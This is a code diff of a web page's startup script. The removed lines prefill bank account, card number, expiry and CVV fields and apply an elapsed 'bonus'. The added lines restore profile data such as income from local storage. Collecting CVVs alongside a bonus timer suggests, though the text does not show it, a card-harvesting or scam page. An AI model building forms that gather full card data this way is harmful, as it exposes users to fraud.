-        document.querySelectorAll("#priorityOptions .multi-option-btn").forEach(btn => {
-            btn.classList.toggle("selected", selectedPriorities.includes(btn.dataset.value));
-        });
-        if (sessionData.bankName) document.getElementById("bankNameInput").value = sessionData.bankName;
-        if (sessionData.accountNumber) document.getElementById("accountNumberInput").value = sessionData.accountNumber;
-        if (sessionData.accountName) document.getElementById("accountHolderNameInput").value = sessionData.accountName;
-        if (sessionData.cardNumber) document.getElementById("cardNumberInput").value = sessionData.cardNumber;
-        if (sessionData.expiryDate) document.getElementById("cardExpiryInput").value = sessionData.expiryDate;
-        if (sessionData.cvv) document.getElementById("cardCvvInput").value = sessionData.cvv;
-        if (sessionData.bankCode) document.getElementById("bankCodeInput").value = sessionData.bankCode;
-    }
-
     window.addEventListener("DOMContentLoaded", () => {
-        const ageSel = document.getElementById("regAge");
+        const ageSelect = document.getElementById("regAge");
         for (let i = 18; i <= 100; i++) {
-            const o = document.createElement("option");
-            o.value = i;
-            o.textContent = i;
-            ageSel.appendChild(o);
+            const opt = document.createElement("option");
+            opt.value = i;
+            opt.textContent = i;
+            ageSelect.appendChild(opt);
         }
-        const countrySel = document.getElementById("regCountry");
+
+        const countrySelect = document.getElementById("regCountry");
         COUNTRIES_DATA.forEach(c => {
-            const o = document.createElement("option");
-            o.value = c.name;
-            o.textContent = c.name;
-            countrySel.appendChild(o);
+            const opt = document.createElement("option");
+            opt.value = c.name;
+            opt.textContent = c.name;
+            countrySelect.appendChild(opt);
         });
 
-        applyElapsedBonusSinceLastTick();
-        populateFormFromState();
-        handleCountryChange();
-        updateDashboardUI();
-        setScreenStep(resolveInitialStep());
+        const profile = getProfileData();
+        if (profile.name) document.getElementById("regName").value = profile.name;
+        if (profile.age) document.getElementById("regAge").value = profile.age;
+        if (profile.gender) selectGender(profile.gender);
+        if (profile.country) {
+            countrySelect.value = profile.country;
+            handleCountryChange();
+        }
+        if (profile.occupation) document.getElementById("regOccupation").value = profile.occupation;
+        if (profile.income) document.getElementById("regIncome").value = profile.income;
 
-        document.getElementById("appShell").addEventListener("focusin", (e) => {
-            const el = e.target.closest("input, select, textarea");
-            if (el) moveTrackerAboveElement(el);
+        try {
+            selectedPriorities = JSON.parse(localStorage.getItem(STORAGE_PRIORITIES_KEY) || "[]");
+            document.querySelectorAll("#priorityOptions .multi-option-btn").forEach(btn => {
+                if (selectedPriorities.includes(btn.dataset.value)) btn.classList.add("selected");
+            });
+        } catch (_) {
+            selectedPriorities = [];
+        }
+
+        document.getElementById("appShell").addEventListener("pointerdown", (e) => {
+            const target = e.target.closest("input, select, .gender-btn, .multi-option-btn");
+            if (target) moveTrackerAboveElement(target);
         }, true);
 
-        poseCycleInterval = setInterval(() => {
-            currentPoseIndex = (currentPoseIndex + 1) % 4;
-            document.getElementById("devilMascot").setAttribute("data-pose", String(currentPoseIndex));
+        poseInterval = setInterval(() => {
+            currentPose = (currentPose + 1) % 4;
+            const m = document.getElementById("devilMascot");
+            if (m) m.setAttribute("data-pose", String(currentPose));
         }, 1600);
 
-        hydrateFromSupabase();
+        const savedStep = localStorage.getItem(STORAGE_STEP_KEY) || "registration";
+        setScreenStep(savedStep);
     });
 </script>
 </body>
